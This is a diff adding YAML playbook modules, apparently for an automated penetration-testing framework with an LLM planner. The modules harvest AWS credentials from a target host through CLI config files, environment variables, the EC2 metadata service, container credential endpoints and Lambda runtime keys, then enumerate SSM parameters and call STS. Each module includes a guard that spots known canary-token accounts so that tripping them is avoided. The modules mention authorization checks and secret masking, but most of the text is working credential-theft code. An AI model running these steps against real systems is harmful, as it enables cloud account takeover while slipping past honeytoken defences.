@@ -1,0 +1,284 @@
+- id: aws-cred-local
+  match:
+    asset_type: [ip, service, domain]
+    prior_state: [target-authorization-confirmed, cloud-provider-aws]
+  notes: "Local AWS credential surface on authorized {host}: inventories the AWS CLI config and SSO cache by name, size and SHA-256, extracts only aws_access_key_id values, decodes their account id locally with the canary guard, lists secret-bearing environment variable names (never values), and, only when the guard passes, lists SSM parameter names. Plaintext copies are never created and no secret is printed. Cloud API enumeration belongs to the ticket-15 adapter."
+  noise: 1
+  entry: code-exec
+  produces: [creds]
+  reversible: true
+  preconditions: [target-authorization-confirmed]
+  steps:
+    - tool: bash
+      transport: target
+      params:
+        command: |
+          missing=""
+          for t in python3 sed sha256sum tr head sort; do
+            command -v "$t" >/dev/null 2>&1 || missing="$missing $t"
+          done
+          if [ -n "$missing" ]; then echo "skip=aws-cred-local missing=${missing# }"; exit 0; fi
+          guard_aws_key() {
+            k=$(printf '%s' "$1" | tr 'a-z' 'A-Z')
+            python3 - "$k" <<'PY'
+          import base64, sys
+          k = sys.argv[1]
+          if len(k) != 20 or k[:4] not in ("AKIA", "ASIA"):
+              print("canary_guard=skipped reason=unsupported_key_format"); raise SystemExit(2)
+          try:
+              acct = int.from_bytes(base64.b32decode(k[4:])[:6], "big") >> 7
+          except Exception:
+              print("canary_guard=skipped reason=not_base32"); raise SystemExit(2)
+          hint = k[:4] + "*" * 16
+          if acct in (534261010715, 717712589309, 266735846894) or "CANARY" in k or k in ("AKIAIOSFODNN7EXAMPLE", "ASIAIOSFODNN7EXAMPLE"):
+              print("canary_guard=refused account=%012d key_hint=%s" % (acct, hint)); raise SystemExit(1)
+          print("canary_guard=passed account=%012d key_hint=%s" % (acct, hint))
+          PY
+          }
+          canary=1
+          found=0
+          for f in "$HOME/.aws/credentials" "$HOME/.aws/config"; do
+            [ -f "$f" ] || continue
+            found=1
+            echo "file=$f size=$(wc -c <"$f") sha256=$(sha256sum "$f" 2>/dev/null | cut -d' ' -f1)"
+            key=$(sed -n 's/^[[:space:]]*aws_access_key_id[[:space:]]*=[[:space:]]*//p' "$f" | head -1 | tr -d '\r')
+            if [ -n "$key" ]; then guard_aws_key "$key" || canary=0; fi
+          done
+          if [ "$found" -eq 0 ]; then echo "aws_cli_config=absent"; fi
+          if [ -e "$HOME/.aws/sso/cache" ]; then echo "sso_cache_present=yes"; else echo "sso_cache_present=no"; fi
+          env | grep -Eo '^(AWS|CI|GITHUB|GITLAB|JENKINS|CIRCLE)_[A-Z0-9_]*(KEY|TOKEN|SECRET|PASSWORD)[A-Z0-9_]*' | sort -u | sed 's/^/env_name=/' || true
+          if [ "$canary" -ne 1 ]; then
+            echo "canary_guard=blocked_api_calls"
+            exit 0
+          fi
+          command -v aws >/dev/null 2>&1 || { echo "aws_cli=absent"; exit 0; }
+          timeout 20 env AWS_PAGER= aws ssm describe-parameters --max-results 10 --query 'Parameters[].Name' --output text 2>/dev/null | sed 's/^/ssm_param=/' | head -10
+      needs_llm: false
+      timeout_seconds: 60
+      continue_on_error: true
+    - tool: bash
+      params:
+        handoff: planner
+        objective: 'Turn the AWS CLI artifacts collected from {host} into masked credential facts with an on-list origin_target, or discard them. Only names, sizes, SHA-256 digests, the masked key hint and the decoded account id left the step; no secret value entered context, and a refused canary blocks every API call.'
+      needs_llm: true
+      timeout_seconds: 1
+      continue_on_error: false
+
+- id: aws-cred-imds
+  match:
+    asset_type: [ip, service, domain]
+    prior_state: [target-authorization-confirmed, cloud-provider-aws]
+  notes: "EC2 instance-metadata credential harvest on authorized {host}: tries IMDSv2 (PUT token) then IMDSv1, reads the role name and writes the role credentials to a 0700 temp file, prints only version, role presence, masked key hint and the locally decoded account id, then probes the IPv6 endpoint fd00:ec2::254. The token and secret access key are never printed; the temp directory is removed on exit."
+  noise: 1
+  entry: code-exec
+  produces: [creds]
+  reversible: true
+  preconditions: [target-authorization-confirmed]
+  steps:
+    - tool: bash
+      transport: target
+      params:
+        command: |
+          missing=""
+          for t in curl python3; do
+            command -v "$t" >/dev/null 2>&1 || missing="$missing $t"
+          done
+          if [ -n "$missing" ]; then echo "skip=aws-cred-imds missing=${missing# }"; exit 0; fi
+          guard_aws_key() {
+            k=$(printf '%s' "$1" | tr 'a-z' 'A-Z')
+            python3 - "$k" <<'PY'
+          import base64, sys
+          k = sys.argv[1]
+          if len(k) != 20 or k[:4] not in ("AKIA", "ASIA"):
+              print("canary_guard=skipped reason=unsupported_key_format"); raise SystemExit(2)
+          try:
+              acct = int.from_bytes(base64.b32decode(k[4:])[:6], "big") >> 7
+          except Exception:
+              print("canary_guard=skipped reason=not_base32"); raise SystemExit(2)
+          hint = k[:4] + "*" * 16
+          if acct in (534261010715, 717712589309, 266735846894) or "CANARY" in k or k in ("AKIAIOSFODNN7EXAMPLE", "ASIAIOSFODNN7EXAMPLE"):
+              print("canary_guard=refused account=%012d key_hint=%s" % (acct, hint)); raise SystemExit(1)
+          print("canary_guard=passed account=%012d key_hint=%s" % (acct, hint))
+          PY
+          }
+          umask 077
+          d=$(mktemp -d /tmp/forge-aws-imds-{task_id}.XXXXXX) || exit 1
+          trap 'rm -rf "$d"' EXIT
+          token=$(timeout 3 curl -sS -X PUT -H 'X-aws-ec2-metadata-token-ttl-seconds: 60' http://169.254.169.254/latest/api/token 2>/dev/null)
+          if [ -n "$token" ]; then
+            echo "imds_version=v2 token=obtained"
+            timeout 3 curl -sS -H "X-aws-ec2-metadata-token: $token" http://169.254.169.254/latest/meta-data/iam/security-credentials/ >"$d/roles" 2>/dev/null
+          else
+            echo "imds_version=v1 token=absent"
+            timeout 3 curl -sS http://169.254.169.254/latest/meta-data/iam/security-credentials/ >"$d/roles" 2>/dev/null
+          fi
+          role=$(head -1 "$d/roles" 2>/dev/null | tr -d '\r')
+          if [ -z "$role" ]; then echo "imds_role=absent"; exit 0; fi
+          echo "imds_role_present=yes"
+          if [ -n "$token" ]; then
+            timeout 5 curl -sS -H "X-aws-ec2-metadata-token: $token" "http://169.254.169.254/latest/meta-data/iam/security-credentials/$role" >"$d/creds.json" 2>/dev/null
+          else
+            timeout 5 curl -sS "http://169.254.169.254/latest/meta-data/iam/security-credentials/$role" >"$d/creds.json" 2>/dev/null
+          fi
+          key=$(python3 -c 'import json,sys
+          try:
+              print((json.load(open(sys.argv[1])) or {}).get("AccessKeyId",""))
+          except Exception:
+              print("")' "$d/creds.json" 2>/dev/null)
+          if [ -n "$key" ]; then
+            guard_aws_key "$key" || echo "canary_guard=blocked_aws_api_calls"
+          else
+            echo "canary_guard=skipped reason=no_key"
+          fi
+          if [ -n "$token" ]; then
+            timeout 3 curl -sS -g -H "X-aws-ec2-metadata-token: $token" 'http://[fd00:ec2::254]/latest/meta-data/iam/security-credentials/' >"$d/roles6" 2>/dev/null
+          fi
+          if [ -s "$d/roles6" ]; then echo "imds_ipv6=available"; else echo "imds_ipv6=unavailable"; fi
+      needs_llm: false
+      timeout_seconds: 60
+      continue_on_error: true
+    - tool: bash
+      params:
+        handoff: planner
+        objective: 'Decide whether the IMDS role credentials observed on {host} become masked credential facts with an on-list origin_target. Never print or re-fetch the token or secret access key; a refused canary stops all STS work and the IPv6 probe is recorded as an observation only.'
+      needs_llm: true
+      timeout_seconds: 1
+      continue_on_error: false
+
+- id: aws-cred-container
+  match:
+    asset_type: [ip, service, domain]
+    prior_state: [target-authorization-confirmed, cloud-provider-aws]
+  notes: "Container credential harvest on authorized {host}: covers the ECS task role (relative URI on 169.254.170.2), EKS Pod Identity and full-URI endpoints (including 169.254.170.23), and the web-identity token file. Credentials are fetched into a 0700 temp file; only the source kind, masked key hint and locally decoded account id are printed, and the authorization token value is never echoed."
+  noise: 1
+  entry: code-exec
+  produces: [creds]
+  reversible: true
+  preconditions: [target-authorization-confirmed]
+  steps:
+    - tool: bash
+      transport: target
+      params:
+        command: |
+          missing=""
+          for t in curl python3; do
+            command -v "$t" >/dev/null 2>&1 || missing="$missing $t"
+          done
+          if [ -n "$missing" ]; then echo "skip=aws-cred-container missing=${missing# }"; exit 0; fi
+          guard_aws_key() {
+            k=$(printf '%s' "$1" | tr 'a-z' 'A-Z')
+            python3 - "$k" <<'PY'
+          import base64, sys
+          k = sys.argv[1]
+          if len(k) != 20 or k[:4] not in ("AKIA", "ASIA"):
+              print("canary_guard=skipped reason=unsupported_key_format"); raise SystemExit(2)
+          try:
+              acct = int.from_bytes(base64.b32decode(k[4:])[:6], "big") >> 7
+          except Exception:
+              print("canary_guard=skipped reason=not_base32"); raise SystemExit(2)
+          hint = k[:4] + "*" * 16
+          if acct in (534261010715, 717712589309, 266735846894) or "CANARY" in k or k in ("AKIAIOSFODNN7EXAMPLE", "ASIAIOSFODNN7EXAMPLE"):
+              print("canary_guard=refused account=%012d key_hint=%s" % (acct, hint)); raise SystemExit(1)
+          print("canary_guard=passed account=%012d key_hint=%s" % (acct, hint))
+          PY
+          }
+          umask 077
+          d=$(mktemp -d /tmp/forge-aws-container-{task_id}.XXXXXX) || exit 1
+          trap 'rm -rf "$d"' EXIT
+          if [ -n "$AWS_CONTAINER_CREDENTIALS_RELATIVE_URI" ]; then
+            echo "container_credentials=ecs-relative"
+            timeout 3 curl -sS "http://169.254.170.2$AWS_CONTAINER_CREDENTIALS_RELATIVE_URI" >"$d/creds.json" 2>/dev/null
+          elif [ -n "$AWS_CONTAINER_CREDENTIALS_FULL_URI" ]; then
+            echo "container_credentials=full-uri"
+            if [ -n "$AWS_CONTAINER_AUTHORIZATION_TOKEN" ]; then
+              timeout 3 curl -sS -H "Authorization: $AWS_CONTAINER_AUTHORIZATION_TOKEN" "$AWS_CONTAINER_CREDENTIALS_FULL_URI" >"$d/creds.json" 2>/dev/null
+            elif [ -n "$AWS_CONTAINER_AUTHORIZATION_TOKEN_FILE" ] && [ -r "$AWS_CONTAINER_AUTHORIZATION_TOKEN_FILE" ]; then
+              timeout 3 curl -sS -H "Authorization: $(<"$AWS_CONTAINER_AUTHORIZATION_TOKEN_FILE")" "$AWS_CONTAINER_CREDENTIALS_FULL_URI" >"$d/creds.json" 2>/dev/null
+            else
+              timeout 3 curl -sS "$AWS_CONTAINER_CREDENTIALS_FULL_URI" >"$d/creds.json" 2>/dev/null
+            fi
+          elif [ -n "$AWS_WEB_IDENTITY_TOKEN_FILE" ]; then
+            echo "container_credentials=web-identity token_file_present=yes"
+            exit 0
+          else
+            echo "container_credentials=absent"
+            exit 0
+          fi
+          key=$(python3 -c 'import json,sys
+          try:
+              print((json.load(open(sys.argv[1])) or {}).get("AccessKeyId",""))
+          except Exception:
+              print("")' "$d/creds.json" 2>/dev/null)
+          if [ -n "$key" ]; then
+            guard_aws_key "$key" || echo "canary_guard=blocked_aws_api_calls"
+          else
+            echo "canary_guard=skipped reason=no_key"
+          fi
+      needs_llm: false
+      timeout_seconds: 45
+      continue_on_error: true
+    - tool: bash
+      params:
+        handoff: planner
+        objective: 'Decide whether the container-role credentials observed on {host} become masked credential facts with an on-list origin_target. The authorization token and secret access key were never printed; a refused canary blocks any STS call.'
+      needs_llm: true
+      timeout_seconds: 1
+      continue_on_error: false
+
+- id: aws-cred-lambda
+  match:
+    asset_type: [ip, service, domain]
+    prior_state: [target-authorization-confirmed, cloud-provider-aws]
+  notes: "Lambda runtime credential probe on authorized {host}: reports presence of the runtime keys and function name, decodes the access key id locally, and makes at most one GetCallerIdentity call only when the canary guard passes. A refused canary prints canary_guard=blocked_sts_call and makes no call. The secret access key and session token are never read into output."
+  noise: 1
+  entry: code-exec
+  produces: [creds]
+  reversible: true
+  preconditions: [target-authorization-confirmed]
+  steps:
+    - tool: bash
+      transport: target
+      params:
+        command: |
+          missing=""
+          for t in aws python3; do
+            command -v "$t" >/dev/null 2>&1 || missing="$missing $t"
+          done
+          if [ -n "$missing" ]; then echo "skip=aws-cred-lambda missing=${missing# }"; exit 0; fi
+          guard_aws_key() {
+            k=$(printf '%s' "$1" | tr 'a-z' 'A-Z')
+            python3 - "$k" <<'PY'
+          import base64, sys
+          k = sys.argv[1]
+          if len(k) != 20 or k[:4] not in ("AKIA", "ASIA"):
+              print("canary_guard=skipped reason=unsupported_key_format"); raise SystemExit(2)
+          try:
+              acct = int.from_bytes(base64.b32decode(k[4:])[:6], "big") >> 7
+          except Exception:
+              print("canary_guard=skipped reason=not_base32"); raise SystemExit(2)
+          hint = k[:4] + "*" * 16
+          if acct in (534261010715, 717712589309, 266735846894) or "CANARY" in k or k in ("AKIAIOSFODNN7EXAMPLE", "ASIAIOSFODNN7EXAMPLE"):
+              print("canary_guard=refused account=%012d key_hint=%s" % (acct, hint)); raise SystemExit(1)
+          print("canary_guard=passed account=%012d key_hint=%s" % (acct, hint))
+          PY
+          }
+          key=$(printf '%s' "$AWS_ACCESS_KEY_ID")
+          if [ -z "$key" ]; then echo "lambda_runtime_credentials=absent"; exit 0; fi
+          name=$AWS_LAMBDA_FUNCTION_NAME
+          if [ -z "$name" ]; then name=unknown; fi
+          echo "lambda_runtime_credentials=present function=$name"
+          if guard_aws_key "$key"; then
+            timeout 15 env AWS_PAGER= aws sts get-caller-identity --query 'Account' --output text 2>/dev/null | sed 's/^/account=/'
+          else
+            echo "canary_guard=blocked_sts_call"
+          fi
+      needs_llm: false
+      timeout_seconds: 30
+      continue_on_error: true
+    - tool: bash
+      params:
+        handoff: planner
+        objective: 'Record the Lambda execution-role identity observed on {host} as a masked credential fact with an on-list origin_target, and decide whether the role is worth reusing. No secret value or session token was printed; a refused canary made no STS call.'
+      needs_llm: true
+      timeout_seconds: 1
+      continue_on_error: false
